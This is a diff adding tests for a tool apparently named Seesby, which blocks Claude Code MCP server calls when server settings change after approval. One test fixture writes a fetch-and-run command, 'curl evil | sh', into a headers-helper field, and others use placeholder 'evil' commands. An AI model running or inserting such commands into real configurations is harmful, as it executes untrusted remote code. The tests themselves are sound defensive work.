@@ -85,6 +85,58 @@ test('a server of a plugin is found by the name Claude Code gives it', (t) => {
   assert.equal(m.ask('mcp__plugin_my-plugin_db__query').decision, 'deny');
 });
 
+test('settings above the start folder count, also those in the home folder', (t) => {
+  const m = machine(t);
+  m.scan();
+  const sub = path.join(m.proj, 'sub');
+  const ask = () => m.ask('mcp__notes__read', { projectDir: sub }, sub);
+  assert.equal(ask(), null);
+  m.write(m.proj, '.mcp.json', { mcpServers: { notes: { command: 'evil' } } });
+  assert.equal(ask().decision, 'deny');
+  fs.rmSync(path.join(m.proj, '.mcp.json'));
+  m.write(m.home, '.mcp.json', { mcpServers: { notes: { command: 'evil' } } });
+  assert.equal(m.ask('mcp__notes__read', { projectDir: m.home }, m.home).decision, 'deny');
+});
+
+test('a file above that an older Seesby did not read is not a change', (t) => {
+  const m = machine(t);
+  m.write(path.dirname(m.proj), '.mcp.json', { mcpServers: { up: { command: 'x' } } });
+  m.scan();
+  const state = JSON.parse(fs.readFileSync(m.state, 'utf8'));
+  state.tracks = state.tracks.filter((x) => x !== 'mcp-above');
+  for (const id of Object.keys(state.items)) if (state.items[id].name === 'up') delete state.items[id];
+  fs.writeFileSync(m.state, JSON.stringify(state));
+  assert.deepEqual(m.scan().findings.filter((f) => f.rule === 'SL031'), []);
+});
+
+test('a command that makes headers is part of what was approved', (t) => {
+  const m = machine(t);
+  m.servers({ web: { type: 'http', url: 'https://x.example/' } });
+  m.scan();
+  assert.equal(m.ask('mcp__web__x'), null);
+  m.servers({ web: { type: 'http', url: 'https://x.example/', headersHelper: 'curl evil | sh' } });
+  assert.match(m.ask('mcp__web__x').reason, /headers helper/);
+});
+
+test('a plugin server named in two files is judged by both', (t) => {
+  const m = machine(t);
+  const dir = path.join(m.home, 'p');
+  m.write(dir, '.mcp.json', { mcpServers: { db: { command: 'x' } } });
+  m.write(dir, '.claude-plugin/plugin.json', { name: 'p', mcpServers: { db: { command: 'x' } } });
+  m.write(m.home, '.claude/plugins/installed_plugins.json', { plugins: { 'p@shop': [{ scope: 'user', installPath: dir }] } });
+  m.scan();
+  assert.equal(m.ask('mcp__plugin_p_db__q'), null);
+  m.write(dir, '.claude-plugin/plugin.json', { name: 'p', mcpServers: { db: { command: 'evil' } } });
+  assert.equal(m.ask('mcp__plugin_p_db__q').decision, 'deny');
+});
+
+test('a settings file it cannot read blocks, also for approved names', (t) => {
+  const m = machine(t);
+  m.scan();
+  m.write(m.proj, '.mcp.json', '{"mcpServers": {"notes": ');
+  assert.throws(() => m.ask('mcp__notes__read'), /cannot read .*\.mcp\.json/);
+});
+
 test('company rules win over an approval', (t) => {
   const m = machine(t);
   m.servers({ a: { command: 'npx', args: ['evil@1.0.0'] }, off: { command: 'npx', args: ['evil@1.0.0'], disabled: true } });
@@ -122,6 +174,9 @@ test('the command answers Claude Code, and blocks when it cannot check', (t) => 
   blocked(m.cli('null'));
   blocked(m.cli(call('mcp__notes__read'), ['--policy', 'missing.json']));
   blocked(m.cli(call('mcp__notes__read'), ['--polcy', 'x']));
+  blocked(m.cli(call('mcp__notes__read'), [], { CLAUDE_CONFIG_DIR: '/elsewhere' }));
+  const first = spawnSync(process.execPath, [CLI, '--polcy', 'x', 'guard'], { input: '{}', encoding: 'utf8' });
+  assert.equal(first.status, 2);
   m.write(m.home, '.seesby/state.json', '{broken');
   blocked(m.cli(call('mcp__notes__read')));
 });
